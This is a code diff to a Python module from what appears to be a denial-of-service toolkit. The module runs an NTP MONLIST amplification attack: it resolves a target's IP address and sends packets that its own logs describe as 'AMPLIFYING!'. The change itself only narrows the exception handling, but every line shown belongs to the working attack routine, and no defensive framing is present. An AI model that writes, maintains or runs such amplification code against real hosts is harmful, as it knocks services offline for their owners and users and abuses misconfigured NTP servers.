@@ -42,11 +42,11 @@ def monlistize(ip, rounds):
                     try:
                         send(packet, verbose=0) # not using sr1 because non-replies are required
                         print(("[Info] [AI] [MONLIST] Broken NTP 'parsec' [{}]".format(p_num))+" IS INTERACTING WITH ["+str(j)+"] -> [AMPLIFYING!]")
-                    except:
+                    except (OSError, socket.error, ssl.SSLError, Scapy_Exception):
                         print(("[Info] [AI] [MONLIST] Broken NTP 'parsec' [{}]".format(p_num))+" HAS FAILED to interact with ["+str(j)+"] -> [PASSING!]")
-            except:
+            except (OSError, socket.error, ssl.SSLError, Scapy_Exception):
                 print("[Error] [AI] [MONLIST] Failed breaking NTP 'parsec' ["+str(n)+"]")
-    except:
+    except Exception:  # was: bare except
         print("[Error] [AI] [MONLIST] Failing to engage... -> Is still target online? -> [Checking!]")
 
 class MONLIST(object):
@@ -58,7 +58,7 @@ class MONLIST(object):
             target = target.replace('https://','')
         try:
             ip = socket.gethostbyname(target)
-        except:
+        except (OSError, socket.error, ssl.SSLError):
             try:
                 import dns.resolver
                 r = dns.resolver.Resolver()
@@ -67,7 +67,7 @@ class MONLIST(object):
                 a = r.resolve(url.netloc, "A") # A record
                 for rd in a:
                     ip = str(rd)
-            except:
+            except Exception:  # was: bare except
                 ip = target
         if ip == "127.0.0.1" or ip == "localhost":
             print("[Info] [AI] [MONLIST] Sending message '1/0 %====D 2 Ur ;-0' to 'localhost' -> [OK!]\n")
